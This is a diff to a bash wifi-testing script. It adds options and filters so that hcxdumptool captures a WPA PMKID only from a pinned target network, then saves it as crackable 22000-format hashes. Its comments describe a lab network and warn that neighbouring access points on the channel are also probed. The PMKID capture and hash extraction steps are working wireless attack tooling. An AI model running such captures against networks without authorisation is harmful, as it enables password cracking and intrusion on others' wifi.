@@ -47,12 +47,13 @@
 set -u
 umask 077   # every artifact this script creates is credential-adjacent
 
-IFACE=""; SSID=""; DO_TARGET=0; MON=""; MON_MADE_BY_US=0; KEEP=0; OUTDIR="$PWD"
+IFACE=""; SSID=""; BSSID_OPT=""; DO_TARGET=0; MON=""; MON_MADE_BY_US=0; KEEP=0; OUTDIR="$PWD"
 CHAN=1   # target sits on 2.4 GHz ch 1; also used as "-c <CHAN>a" for hcxdumptool
 while [ $# -gt 0 ]; do
   case "$1" in
     --iface)  IFACE="${2:-}"; shift 2 ;;
     --ssid)   SSID="${2:-}"; shift 2 ;;
+    --bssid)  BSSID_OPT="${2:-}"; shift 2 ;;
     --target) DO_TARGET=1; shift ;;
     --out)    OUTDIR="${2:-}"; shift 2 ;;
     -h|--help) sed -n '2,35p' "$0"; exit 0 ;;
@@ -306,11 +307,33 @@ fi
 if [ "$SEEN" -gt 0 ]; then
   ok "airdump saw $SEEN distinct MACs on 2.4 GHz - RX works"
   RX=1
-  [ -n "$SSID" ] && TARGET_BSSID="$(awk -F, -v s="$SSID" '$1 ~ /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/ && index($0, s) > 0 {print $1; exit}' "$APCSV")"
-  if [ -n "$TARGET_BSSID" ]; then
-    ok "target '$SSID' visible: BSSID $TARGET_BSSID"
-  else
-    warn "target '$SSID' not in this 25 s window (only 2.4 GHz was surveyed)"
+  TARGET_BSSID=""
+  if [ -n "$BSSID_OPT" ]; then
+    TARGET_BSSID="$BSSID_OPT"
+    ok "target pinned by --bssid: $TARGET_BSSID"
+  elif [ -n "$SSID" ]; then
+    # AP section only, EXACT ESSID equality (trimmed), and ambiguity is fatal.
+    # A substring match here would happily select a neighbour: on this network
+    # "LAB_WIFI_2.4" (Ralink, ch 9) sits next to the intended
+    # "LAB_WIFI_ROUTER_2.4" (Broadcom, ch 1), and --ssid LAB_WIFI would have
+    # attacked the wrong building.
+    MATCHES="$(awk -F, -v s="$SSID" '
+      BEGIN { ap = 1 }
+      /^$/ || /Station MAC/ { ap = 0 }
+      ap && $1 ~ /^[0-9a-fA-F][0-9a-fA-F]:[0-9a-fA-F][0-9a-fA-F]:/ {
+        for (i = 1; i <= NF; i++) {
+          f = $i; gsub(/^ +| +$/, "", f)
+          if (f == s) { print $1; break }
+        }
+      }' "$APCSV" | sort -u)"
+    N="$(printf '%s\n' "$MATCHES" | grep -c ':')"
+    case "$N" in
+      1) TARGET_BSSID="$(printf '%s\n' "$MATCHES" | head -1)"
+         ok "target '$SSID' resolved: BSSID $TARGET_BSSID" ;;
+      0) warn "no exact ESSID match for '$SSID' in this window (2.4 GHz only; try --bssid)" ;;
+      *) bad "ESSID '$SSID' matches $N BSSIDs - refusing to guess which one is yours; pass --bssid"
+         printf '%s\n' "$MATCHES" | sed 's/^/         /' ;;
+    esac
   fi
 elif command -v tcpdump >/dev/null; then
   timeout 12 tcpdump -I -i "$MON" -w "$WORK/rx.pcap" >/dev/null 2>&1
@@ -353,22 +376,32 @@ if [ "$DO_TARGET" = 1 ] && [ -n "$SSID" ]; then
   [ -z "$BSSID" ] && BSSID=$(iw dev "$IFACE" scan 2>/dev/null | awk -v s="$SSID" '/^BSS /{b=$2} $0=="SSID: "s{print b; exit}')
   if [ -n "$BSSID" ]; then
     ok "target BSSID: $BSSID"
-    note "hcxdumptool for 75 s (PMKID needs no client and no deauth)..."
     # Flags verified against hcxdumptool 7.1.2 the hard way: output is -w (NOT -o),
-    # the channel needs a band suffix (1a), there is NO --bssid= option, and a BPF
-    # filter on the AP's MAC blinds it (it discovers APs from received beacons).
-    # So: lock the channel, no filter, and accept that neighbours on this channel
-    # are also probed - that is why --out/--bssid pinning matters on a busy band.
+    # the channel needs a band suffix (1a), and there is NO --bssid= option. A MAC BPF
+    # filter made things WORSE: hcxdumptool discovers APs from received beacons, so the
+    # filter that looked like scoping blinded it (its own log: "a too restrictive
+    # Berkeley Packet Filter"). It therefore sees the whole channel, and the scope
+    # guarantee is enforced AFTER the fact, on the hashes - see the field-4 filter.
+    note "hcxdumptool for 75 s on ch $CHAN: PMKID needs no client and no deauth."
+    warn "the capture is channel-wide - other APs on ch $CHAN are probed during the window"
     timeout 75 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$WORK/pmkid.pcapng" --rds=2 -t 4 >"$WORK/hcx.log" 2>&1
-    HASHES=0
+    TB_MAC="$(printf '%s' "$BSSID" | tr -d ':-' | tr 'ABCDEF' 'abcdef')"
+    ALL=0; HASHES=0
     if [ -s "$WORK/pmkid.pcapng" ] && hcxpcapngtool -o "$WORK/hash.22000" "$WORK/pmkid.pcapng" >/dev/null 2>&1; then
-      HASHES="$(grep -c '^WPA' "$WORK/hash.22000" 2>/dev/null)"; HASHES="${HASHES:-0}"
+      ALL="$(grep -c '^WPA' "$WORK/hash.22000" 2>/dev/null)"; ALL="${ALL:-0}"
+      case "$ALL" in ''|*[!0-9]*) ALL=0 ;; esac
+      # In a 22000 line, field 4 is the AP MAC (colon-free, lowercase) for BOTH
+      # WPA*01* (PMKID) and WPA*02* (EAPOL) records.
+      awk -F'*' -v m="$TB_MAC" '$4 == m' "$WORK/hash.22000" > "$WORK/hash.target.22000" 2>/dev/null
+      HASHES="$(grep -c '^WPA' "$WORK/hash.target.22000" 2>/dev/null)"; HASHES="${HASHES:-0}"
+      case "$HASHES" in ''|*[!0-9]*) HASHES=0 ;; esac
     fi
+    [ "$ALL" -gt "$HASHES" ] && note "discarded $((ALL - HASHES)) hash(es) belonging to other BSSIDs"
     if [ "$HASHES" -gt 0 ]; then
-      if grep -q "PMKID" "$WORK/hash.22000" 2>/dev/null; then
-        ok "PMKID captured"
-        save_out "$WORK/pmkid.pcapng" pmkid pcapng
-        save_out "$WORK/hash.22000" hash 22000
+      if grep -q "PMKID" "$WORK/hash.target.22000" 2>/dev/null; then
+        ok "PMKID captured for the pinned target only"
+        save_out "$WORK/pmkid.pcapng" pmkid-channel pcapng
+        save_out "$WORK/hash.target.22000" hash 22000
         if [ -n "$SAVED" ]; then
           # %q so a path containing a quote or a $ prints as a literal argument
           # instead of becoming a command line someone pastes into a root shell.
